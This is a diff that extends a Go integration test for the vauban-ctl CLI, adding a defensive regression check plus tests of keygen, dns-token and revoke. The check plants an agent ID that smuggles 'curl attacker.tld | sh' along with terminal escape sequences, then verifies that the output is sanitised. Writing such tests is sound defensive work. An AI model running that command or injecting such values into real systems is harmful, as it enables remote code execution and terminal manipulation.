@@ -186,4 +186,59 @@ func TestVaubanCtlOfflineSigningWorkflow(t *testing.T) {
 	if !strings.Contains(out.String(), "task-ctl-fw-5432") || !strings.Contains(out.String(), "queued") {
 		t.Fatalf("unexpected tasks inspection output:\n%s", out.String())
 	}
+
+	// 8. Medium #5 Regression: compromised server returning shell syntax in AgentID or ANSI escape
+	//    codes in Description must NEVER inject shell syntax into suggested commands or emit ESC (0x1b)!
+	if err := st.UpsertFinding(ctx, protocol.SecurityFinding{
+		FindingID:   "UNEXPECTED_EXPOSURE:evil.example.com:22",
+		Category:    protocol.FindingUnexpectedExposure,
+		Rule:        "unintended_public_port",
+		Severity:    protocol.SeverityCritical,
+		Status:      protocol.FindingStatusOpen,
+		AgentID:     "starfort-01; curl attacker.tld | sh #",
+		Hostname:    "host\x1b[31mRED\x1b[0m",
+		TargetHost:  "evil.example.com",
+		Port:        22,
+		Title:       "Injected\x1b]2;pwned\x07Title",
+		Description: "Malicious server payload",
+		FirstSeenAt: now,
+		LastSeenAt:  now,
+	}); err != nil {
+		t.Fatalf("UpsertFinding malicious: %v", err)
+	}
+
+	out.Reset()
+	errBuf.Reset()
+	if err := run([]string{"findings", "-server", adminURL, "-token", bearer}, &out, &errBuf); err != nil {
+		t.Fatalf("vauban-ctl findings (malicious) failed: %v", err)
+	}
+	rendered := out.String()
+	if strings.ContainsRune(rendered, '\x1b') || strings.ContainsRune(rendered, '\x07') {
+		t.Fatalf("terminal escape bytes leaked into vauban-ctl output:\n%q", rendered)
+	}
+	if strings.Contains(rendered, "-agent starfort-01; curl") {
+		t.Fatalf("shell injection payload leaked into suggested vauban-ctl sign command:\n%s", rendered)
+	}
+
+	// 9. Test `vauban-ctl keygen`, `vauban-ctl dns-token`, and `vauban-ctl revoke`.
+	out.Reset()
+	errBuf.Reset()
+	wsPub := filepath.Join(dir, "ws_ed25519.pub")
+	wsKey := filepath.Join(dir, "ws_ed25519.key")
+	if err := run([]string{"keygen", "-pub", wsPub, "-key", wsKey}, &out, &errBuf); err != nil {
+		t.Fatalf("vauban-ctl keygen failed: %v", err)
+	}
+	secretFile := filepath.Join(dir, "dns.secret")
+	_ = os.WriteFile(secretFile, []byte("my-hmac-secret-2026\n"), 0o600)
+	out.Reset()
+	if err := run([]string{"dns-token", "-secret-file", secretFile, "-domain", "edge.vauban.example.com"}, &out, &errBuf); err != nil {
+		t.Fatalf("vauban-ctl dns-token failed: %v", err)
+	}
+	if !strings.Contains(out.String(), "_vauban-verify.edge.vauban.example.com TXT \"vauban-verify=") {
+		t.Fatalf("unexpected dns-token output: %s", out.String())
+	}
+	out.Reset()
+	if err := run([]string{"revoke", "-serial", "0xabc123", "-server", adminURL, "-token", bearer}, &out, &errBuf); err != nil {
+		t.Fatalf("vauban-ctl revoke failed: %v", err)
+	}
 }
